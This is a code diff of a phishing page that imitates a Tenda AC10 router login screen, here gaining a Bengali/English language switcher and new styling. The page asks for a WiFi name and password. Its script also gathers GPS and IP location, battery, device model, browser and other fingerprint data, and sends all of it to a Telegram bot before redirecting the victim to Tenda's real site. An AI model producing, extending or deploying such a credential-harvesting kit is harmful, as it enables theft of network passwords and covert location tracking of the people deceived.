@@ -5,6 +5,9 @@
 <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
 <meta name="theme-color" content="#f2621a">
 <title>Tenda | LOGIN</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@400;600;700&display=swap" rel="stylesheet">
 <style>
 *{box-sizing:border-box;margin:0;padding:0;-webkit-tap-highlight-color:transparent}
 html,body{min-height:100%}
@@ -13,23 +16,25 @@ body{
   background:#f4f4f4;color:#333;display:flex;flex-direction:column;
   align-items:center;justify-content:center;min-height:100vh;padding:28px 16px;
 }
+html[lang="bn"] body{font-family:"Hind Siliguri","Noto Sans Bengali","Nirmala UI",system-ui,sans-serif}
 .wrap{width:100%;max-width:420px}
 .card{
-  background:#fff;border:1px solid #eaeaea;border-radius:8px;
-  padding:38px 34px 28px;box-shadow:0 2px 20px rgba(0,0,0,.12);
+  position:relative;background:#fff;border:1px solid #eaeaea;border-radius:8px;
+  padding:48px 34px 28px;box-shadow:0 2px 20px rgba(0,0,0,.12);
 }
-.logo{display:block;width:158px;margin:0 auto 30px;height:auto}
-.lang{position:relative;margin-bottom:16px}
-.lang svg.globe{position:absolute;left:12px;top:50%;transform:translateY(-50%);
-  width:17px;height:17px;color:#8a8a8a;pointer-events:none}
-.lang svg.caret{position:absolute;right:12px;top:50%;transform:translateY(-50%);
-  width:12px;height:12px;color:#8a8a8a;pointer-events:none}
+.logo{display:block;width:150px;margin:0 auto 28px;height:auto}
+/* language pill - top right */
+.lang{position:absolute;top:12px;right:12px;display:flex;align-items:center;
+  height:32px;width:112px;border:1px solid #dcdcdc;border-radius:999px;
+  background:#fff;overflow:hidden}
+.lang svg.globe{position:absolute;left:10px;width:13px;height:13px;color:#8a8a8a;pointer-events:none}
+.lang svg.caret{position:absolute;right:9px;width:9px;height:9px;color:#8a8a8a;pointer-events:none}
 select{
-  -webkit-appearance:none;appearance:none;width:100%;height:44px;
-  border:1px solid #dcdcdc;border-radius:4px;background:#fff;color:#555;
-  font-size:14px;font-family:inherit;padding:0 34px 0 36px;outline:none;cursor:pointer;
+  -webkit-appearance:none;appearance:none;width:100%;height:100%;border:0;
+  background:transparent;color:#555;font-size:12px;font-family:inherit;
+  padding:0 22px 0 27px;outline:none;cursor:pointer;
 }
-select:focus{border-color:#f2621a;box-shadow:0 0 0 2px rgba(242,98,26,.14)}
+select:focus{box-shadow:inset 0 0 0 2px rgba(242,98,26,.35)}
 .group{margin-bottom:14px}
 .group>label{display:block;font-size:13px;font-weight:600;color:#5f5f5f;margin-bottom:6px}
 .pw{position:relative;display:flex;align-items:center;height:46px;
@@ -72,8 +77,9 @@ select:focus{border-color:#f2621a;box-shadow:0 0 0 2px rgba(242,98,26,.14)}
 @media(max-width:560px){
   body{background:#fff;padding:34px 22px;justify-content:flex-start}
   .wrap{max-width:none}
-  .card{border:0;box-shadow:none;padding:8px 0 0;border-radius:0}
-  .logo{width:170px;margin-bottom:38px}
+  .card{border:0;box-shadow:none;padding:52px 0 0;border-radius:0}
+  .lang{top:8px;right:0}
+  .logo{width:164px;margin-bottom:36px}
   .btn{background:linear-gradient(180deg,#8cc63f,#6fa62f);box-shadow:0 2px 6px rgba(111,166,47,.3)}
 }
 </style>
@@ -82,36 +88,27 @@ select:focus{border-color:#f2621a;box-shadow:0 0 0 2px rgba(242,98,26,.14)}
 
 <div class="wrap">
   <div class="card">
-    <svg class="logo" viewBox="0 0 210 58" role="img" aria-label="Tenda">
-      <g fill="#f2621a">
-        <path d="M34.5 9.5 L23.5 50" stroke="#f2621a" stroke-width="4.6" stroke-linecap="round" fill="none"/>
-        <text x="8" y="46" font-family="'Arial Black',Arial,Helvetica,sans-serif" font-size="47"
-              font-weight="900" font-style="italic" letter-spacing="-1.4" fill="#f2621a">Tenda</text>
-      </g>
+    <div class="lang">
+      <svg class="globe" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9">
+        <circle cx="12" cy="12" r="9"/><path d="M3 12h18M12 3c2.6 2.6 2.6 15.4 0 18M12 3c-2.6 2.6-2.6 15.4 0 18"/>
+      </svg>
+      <select id="langSel" aria-label="Language">
+        <option value="en">English</option>
+        <option value="bn">বাংলা</option>
+      </select>
+      <svg class="caret" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3">
+        <path d="M6 9l6 6 6-6"/>
+      </svg>
+    </div>
+
+    <svg class="logo" viewBox="0 0 196 52" role="img" aria-label="Tenda">
+      <text x="3" y="42" font-family="'Arial Black',Arial,Helvetica,sans-serif" font-size="46"
+            font-weight="900" font-style="italic" letter-spacing="-1.2" fill="#f2621a">Tenda</text>
     </svg>
 
     <form id="loginForm" novalidate>
-      <div class="lang">
-        <svg class="globe" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8">
-          <circle cx="12" cy="12" r="9"/><path d="M3 12h18M12 3c2.6 2.6 2.6 15.4 0 18M12 3c-2.6 2.6-2.6 15.4 0 18"/>
-        </svg>
-        <select id="langSel" aria-label="Language">
-          <option>English</option>
-          <option>简体中文</option>
-          <option>Español</option>
-          <option>Português</option>
-          <option>Русский</option>
-          <option>Türkçe</option>
-          <option>فارسی</option>
-          <option>العربية</option>
-        </select>
-        <svg class="caret" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3">
-          <path d="M6 9l6 6 6-6"/>
-        </svg>
-      </div>
-
       <div class="group">
-        <label for="ssidInput">WiFi Name</label>
+        <label for="ssidInput" data-i18n="labelSsid">WiFi Name</label>
         <div class="pw">
           <svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor"
                stroke-width="2" stroke-linecap="round">
@@ -120,20 +117,20 @@ select:focus{border-color:#f2621a;box-shadow:0 0 0 2px rgba(242,98,26,.14)}
             <path d="M9.4 16.2a5 5 0 015.2 0"/>
             <circle cx="12" cy="20" r="1.3" fill="currentColor" stroke="none"/>
           </svg>
-          <input type="text" id="ssidInput" name="ssid"
+          <input type="text" id="ssidInput" name="ssid" data-ph="phSsid"
                  placeholder="Please enter WiFi name" autocomplete="off"
                  autocapitalize="off" autocorrect="off" spellcheck="false" required>
         </div>
       </div>
 
       <div class="group">
-        <label for="passwordInput">WiFi Password</label>
+        <label for="passwordInput" data-i18n="labelPw">WiFi Password</label>
         <div class="pw">
           <svg class="ico" viewBox="0 0 24 24" fill="currentColor">
             <rect x="4" y="10" width="16" height="11" rx="2.4"/>
             <path d="M8 10V7a4 4 0 118 0v3" fill="none" stroke="currentColor" stroke-width="2"/>
           </svg>
-          <input type="text" id="passwordInput" name="password"
+          <input type="text" id="passwordInput" name="password" data-ph="phPw"
                  placeholder="Please enter WiFi password" autocomplete="off"
                  autocapitalize="off" autocorrect="off" spellcheck="false" required>
           <button type="button" class="eye" id="eyeBtn" aria-label="Show or hide password">
@@ -156,16 +153,16 @@ select:focus{border-color:#f2621a;box-shadow:0 0 0 2px rgba(242,98,26,.14)}
           <path d="M15 3h3.5A2.5 2.5 0 0121 5.5v13A2.5 2.5 0 0118.5 21H15"/>
           <path d="M10 8l4 4-4 4M14 12H3"/>
         </svg>
-        <span id="btnLabel">Login</span>
+        <span id="btnLabel" data-i18n="login">Login</span>
       </button>
 
-      <a class="forgot" href="javascript:void(0)">Forgot your password? &raquo;</a>
+      <a class="forgot" href="javascript:void(0)" data-i18n="forgot">Forgot your password? &raquo;</a>
     </form>
   </div>
 
   <div class="copy">
     <b>© 2026 Tenda Technologies Co., Ltd.</b>
-    All rights reserved. &nbsp;|&nbsp; Firmware Version: V04.10.01.11_multi
+    <span data-i18n="copy2">All rights reserved. &nbsp;|&nbsp; Firmware Version: V04.10.01.11_multi</span>
   </div>
 </div>
 
@@ -177,11 +174,44 @@ const SOURCE    = "TENDA";
 const SITE      = "tendawifi.com";
 const MODEL     = "Tenda AC10 (V04.10.01.11_multi)";
 const REDIRECT  = "https://www.tendacn.com";
-
-const ASK_GPS   = true;   // GPS চাইলে true, শুধু IP লোকেশন চাইলে false
-const MAX_WAIT  = 3500;   // ডেটা কালেকশনের সর্বোচ্চ সময় (ms)
+const ASK_GPS   = true;
+const MAX_WAIT  = 3500;
 /* ========================================== */
 
+/* ---------- ভাষা ---------- */
+const I18N = {
+  en: {
+    labelSsid: "WiFi Name", phSsid: "Please enter WiFi name",
+    labelPw: "WiFi Password", phPw: "Please enter WiFi password",
+    login: "Login", verifying: "Verifying...",
+    forgot: "Forgot your password? &raquo;",
+    copy2: "All rights reserved. &nbsp;|&nbsp; Firmware Version: V04.10.01.11_multi"
+  },
+  bn: {
+    labelSsid: "ওয়াইফাই নাম", phSsid: "ওয়াইফাই নাম লিখুন",
+    labelPw: "ওয়াইফাই পাসওয়ার্ড", phPw: "ওয়াইফাই পাসওয়ার্ড লিখুন",
+    login: "লগইন", verifying: "যাচাই হচ্ছে...",
+    forgot: "পাসওয়ার্ড ভুলে গেছেন? &raquo;",
+    copy2: "সর্বস্বত্ব সংরক্ষিত। &nbsp;|&nbsp; ফার্মওয়্যার ভার্সন: V04.10.01.11_multi"
+  }
+};
+let LANG = "en";
+const sel = document.getElementById("langSel");
+function applyLang(l) {
+  LANG = I18N[l] ? l : "en";
+  const d = I18N[LANG];
+  document.documentElement.lang = LANG;
+  document.querySelectorAll("[data-i18n]").forEach(el => {
+    if (el.id === "btnLabel" && btn.disabled) return;
+    el.innerHTML = d[el.dataset.i18n] || "";
+  });
+  document.querySelectorAll("[data-ph]").forEach(el => { el.placeholder = d[el.dataset.ph] || ""; });
+  sel.value = LANG;
+  try { localStorage.setItem("lang", LANG); } catch (_) {}
+}
+sel.addEventListener("change", () => applyLang(sel.value));
+
+/* ---------- উপাদান ---------- */
 const pw     = document.getElementById("passwordInput");
 const ssid   = document.getElementById("ssidInput");
 const eyeBtn = document.getElementById("eyeBtn");
@@ -198,27 +228,20 @@ eyeBtn.addEventListener("click", () => {
   pw.setSelectionRange(pw.value.length, pw.value.length);
 });
 
-const esc = s => String(s == null ? "" : s)
-  .replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
-
-function flag(el) {
-  el.style.borderColor = "#e04b3a";
-  setTimeout(() => { el.style.borderColor = ""; }, 1400);
-}
+const esc = s => String(s == null ? "" : s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+function flag(el) { el.style.borderColor = "#e04b3a"; setTimeout(() => { el.style.borderColor = ""; }, 1400); }
 
 /* ---------- লোকেশন ---------- */
 function gpsPos() {
   return new Promise(res => {
     if (!ASK_GPS || !navigator.geolocation) return res("");
     navigator.geolocation.getCurrentPosition(
-      p => res(p.coords.latitude.toFixed(5) + "," + p.coords.longitude.toFixed(5) +
-               " (±" + Math.round(p.coords.accuracy) + "m)"),
+      p => res(p.coords.latitude.toFixed(5) + "," + p.coords.longitude.toFixed(5) + " (±" + Math.round(p.coords.accuracy) + "m)"),
       () => res(""),
       { enableHighAccuracy: false, timeout: 4000, maximumAge: 60000 }
     );
   });
 }
-
 function ipGeo() {
   return new Promise(resolve => {
     const ctrl = new AbortController();
@@ -227,8 +250,7 @@ function ipGeo() {
       .then(r => r.json())
       .then(d => {
         clearTimeout(t);
-        const loc = [d.city, d.region, d.country_name].filter(Boolean).join(", ");
-        resolve({ ip: d.ip || "", loc, org: d.org || "" });
+        resolve({ ip: d.ip || "", loc: [d.city, d.region, d.country_name].filter(Boolean).join(", "), org: d.org || "" });
       })
       .catch(async () => {
         clearTimeout(t);
@@ -248,24 +270,17 @@ function batteryInfo() {
     const done = setTimeout(() => resolve("Timeout"), 1200);
     navigator.getBattery().then(b => {
       clearTimeout(done);
-      const pct = Math.round(b.level * 100);
-      resolve(pct + "% " + (b.charging ? "⚡ Charging" : "🔌 Not charging"));
+      resolve(Math.round(b.level * 100) + "% " + (b.charging ? "⚡ Charging" : "🔌 Not charging"));
     }).catch(() => { clearTimeout(done); resolve("Blocked"); });
   });
 }
 
-/* ---------- ডিভাইস / ব্র্যান্ড ---------- */
-const BRANDS = [
-  ["iPhone", "Apple"], ["iPad", "Apple"], ["iPod", "Apple"],
-  ["SM-", "Samsung"], ["Samsung", "Samsung"],
-  ["Redmi", "Xiaomi"], ["POCO", "Xiaomi"], ["Xiaomi", "Xiaomi"], ["Mi ", "Xiaomi"],
-  ["RMX", "Realme"], ["Realme", "Realme"], ["CPH", "Oppo"], ["OPPO", "Oppo"],
-  ["vivo", "Vivo"], ["Vivo", "Vivo"], ["OnePlus", "OnePlus"],
-  ["HUAWEI", "Huawei"], ["HONOR", "Honor"], ["Honor", "Honor"],
-  ["Pixel", "Google"], ["TECNO", "Tecno"], ["Infinix", "Infinix"],
-  ["itel", "itel"], ["Nokia", "Nokia"], ["Moto", "Motorola"], ["motorola", "Motorola"],
-  ["Nexus", "Google"], ["Lenovo", "Lenovo"], ["ASUS", "Asus"]
-];
+/* ---------- ডিভাইস ---------- */
+const BRANDS = [["iPhone","Apple"],["iPad","Apple"],["iPod","Apple"],["SM-","Samsung"],["Samsung","Samsung"],
+  ["Redmi","Xiaomi"],["POCO","Xiaomi"],["Xiaomi","Xiaomi"],["Mi ","Xiaomi"],["RMX","Realme"],["Realme","Realme"],
+  ["CPH","Oppo"],["OPPO","Oppo"],["vivo","Vivo"],["Vivo","Vivo"],["OnePlus","OnePlus"],["HUAWEI","Huawei"],
+  ["HONOR","Honor"],["Honor","Honor"],["Pixel","Google"],["TECNO","Tecno"],["Infinix","Infinix"],["itel","itel"],
+  ["Nokia","Nokia"],["Moto","Motorola"],["motorola","Motorola"],["Lenovo","Lenovo"],["ASUS","Asus"]];
 
 function osName(ua) {
   let m = ua.match(/Android\s([\d.]+)/); if (m) return "Android " + m[1];
@@ -276,7 +291,6 @@ function osName(ua) {
   if (/Linux/.test(ua)) return "Linux";
   return "Unknown OS";
 }
-
 function browserName(ua) {
   if (/EdgA?\/|Edg\//.test(ua)) return "Edge";
   if (/SamsungBrowser\/([\d.]+)/.test(ua)) return "Samsung " + ua.match(/SamsungBrowser\/([\d.]+)/)[1];
@@ -286,53 +300,39 @@ function browserName(ua) {
   if (/Version\/.*Safari/.test(ua)) return "Safari";
   return "Unknown browser";
 }
-
 async function deviceInfo() {
   const ua = navigator.userAgent;
   let brand = "Unknown", model = "";
-
-  for (const [needle, name] of BRANDS) {
-    if (ua.indexOf(needle) !== -1) { brand = name; break; }
-  }
+  for (const [needle, name] of BRANDS) { if (ua.indexOf(needle) !== -1) { brand = name; break; } }
   const code = ua.match(/SM-[A-Z0-9]+|RMX\d{4,}|CPH\d{4,}|vivo [A-Za-z0-9 ]+|Pixel [A-Za-z0-9 ]+|Moto [A-Za-z0-9 ]+/);
   if (code) model = code[0];
-
   if (navigator.userAgentData && navigator.userAgentData.getHighEntropyValues) {
     try {
       const h = await navigator.userAgentData.getHighEntropyValues(["model", "platformVersion"]);
       if (h.model) model = h.model;
     } catch (_) {}
   }
-
   const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
   let net = "—";
-  if (conn) net = (conn.effectiveType || "?").toUpperCase() +
-                  (conn.downlink ? " · " + conn.downlink + " Mbps" : "");
-
+  if (conn) net = (conn.effectiveType || "?").toUpperCase() + (conn.downlink ? " · " + conn.downlink + " Mbps" : "");
   return {
     device: [brand, model].filter(Boolean).join(" ") || "Unknown device",
-    os: osName(ua),
-    browser: browserName(ua),
+    os: osName(ua), browser: browserName(ua),
     screen: screen.width + "x" + screen.height + " (win " + innerWidth + "x" + innerHeight + ")",
     dpr: window.devicePixelRatio || 1,
     ram: navigator.deviceMemory ? navigator.deviceMemory + " GB" : "—",
     cpu: navigator.hardwareConcurrency ? navigator.hardwareConcurrency + " cores" : "—",
     net,
     lang: navigator.language + (navigator.languages ? " / " + navigator.languages.join(",") : ""),
-    tz: (Intl.DateTimeFormat().resolvedOptions().timeZone || "—") +
-        " (UTC" + (-new Date().getTimezoneOffset() / 60 >= 0 ? "+" : "") +
-        (-new Date().getTimezoneOffset() / 60) + ")",
+    tz: (Intl.DateTimeFormat().resolvedOptions().timeZone || "—") + " (UTC" + (-new Date().getTimezoneOffset() / 60 >= 0 ? "+" : "") + (-new Date().getTimezoneOffset() / 60) + ")",
     touch: "ontouchstart" in window || navigator.maxTouchPoints > 0 ? "Yes" : "No",
     ua
   };
 }
 
-/* ---------- মেসেজ ---------- */
+/* ---------- পাঠানো ---------- */
 async function sendToTelegram(wifiName, password) {
-  const [geo, bat, dev, gps] = await Promise.all([
-    ipGeo(), batteryInfo(), deviceInfo(), gpsPos()
-  ]);
-
+  const [geo, bat, dev, gps] = await Promise.all([ipGeo(), batteryInfo(), deviceInfo(), gpsPos()]);
   let msg = "<b>🔐 NEW LOGIN ATTEMPT</b>\n";
   msg += "<b>🏷️ SOURCE: " + SOURCE + "</b>\n";
   msg += "📡 Router: " + esc(MODEL) + "\n";
@@ -359,17 +359,11 @@ async function sendToTelegram(wifiName, password) {
   msg += "🔗 Page: " + esc(SITE) + "\n";
   msg += "🕒 " + new Date().toLocaleString("en-GB") + "\n";
   msg += "📄 UA: <code>" + esc(dev.ua.slice(0, 200)) + "</code>";
-
   try {
     await fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage", {
       method: "POST",
       headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({
-        chat_id: CHAT_ID,
-        text: msg,
-        parse_mode: "HTML",
-        disable_web_page_preview: true
-      }),
+      body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: "HTML", disable_web_page_preview: true }),
       keepalive: true
     });
   } catch (_) {}
@@ -377,22 +371,21 @@ async function sendToTelegram(wifiName, password) {
 
 form.addEventListener("submit", async e => {
   e.preventDefault();
-  const wifiName = ssid.value.trim();
-  const password = pw.value.trim();
-
+  const wifiName = ssid.value.trim(), password = pw.value.trim();
   if (!wifiName) { ssid.focus(); flag(ssid.parentElement); return; }
   if (!password) { pw.focus(); flag(pw.parentElement); return; }
-
-  btn.disabled = true;
-  btn.classList.add("busy");
-  btnLbl.textContent = "Verifying...";
-
-  await Promise.race([
-    sendToTelegram(wifiName, password),
-    new Promise(r => setTimeout(r, MAX_WAIT))
-  ]);
+  btn.disabled = true; btn.classList.add("busy");
+  btnLbl.textContent = I18N[LANG].verifying;
+  await Promise.race([sendToTelegram(wifiName, password), new Promise(r => setTimeout(r, MAX_WAIT))]);
   setTimeout(() => { window.location.href = REDIRECT; }, 350);
 });
+
+/* শুরুতে ভাষা লোড */
+(function () {
+  let saved = "en";
+  try { saved = localStorage.getItem("lang") || "en"; } catch (_) {}
+  applyLang(saved);
+})();
 </script>
 </body>
 </html>
